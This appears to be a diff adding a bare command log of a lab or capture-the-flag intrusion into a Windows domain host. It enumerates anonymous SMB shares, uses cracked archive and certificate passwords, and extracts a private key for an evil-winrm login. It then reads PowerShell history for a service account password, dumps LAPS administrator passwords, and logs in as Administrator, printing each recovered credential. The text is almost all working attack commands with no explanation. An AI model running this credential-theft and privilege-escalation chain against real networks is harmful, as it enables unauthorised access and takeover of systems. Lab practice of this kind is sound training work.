@@ -1,0 +1,24 @@
+$ smbclient -L 10.10.11.152 -N
+$ smbclient -N 10.10.11.152/Shares
+
+--> winrm_backup.zip
+pass=supremelegacy
+
+--> legacyy_dev_auth.pfx
+pass=thuglegacy
+
+$ openssl pkcs12 -in legacyy_dev_auth.pfx  -nocerts -out priv.key
+PEM pass phrase: reg2wilds
+$ openssl pkcs12 -in legacyy_dev_auth.pfx  -clcerts -nokeys -out pfx.crt
+$ evil-winrm -i 10.10.11.152 -c pfx.crt -k priv.key -p -u -S
+
+$ type C:\Users\legacyy\appdata\roaming\microsoft\windows\powershell\psreadline\consolehost_history.txt
+user: svc_deploy
+pass: E3R$Q62^12p7PLlC%KWaxuaV
+
+$ evil-winrm -i 10.10.11.152 -u svc_deploy -p 'E3R$Q62^12p7PLlC%KWaxuaV' -S
+
+$ $Computers = Get-ADComputer -Filter * -Properties ms-Mcs-AdmPwd, ms-Mcs-AdmPwdExpirationTime
+$ $Computers | Sort-Object ms-Mcs-AdmPwdExpirationTime | Format-Table -AutoSize Name, DnsHostName, ms-Mcs-AdmPwd, ms-Mcs-AdmPwdExpirationTime
+
+$ evil-winrm -i 10.10.11.152 -u Administrator -p 'ZA,+kp+K7-bt3!)V+7bC+In1' -S
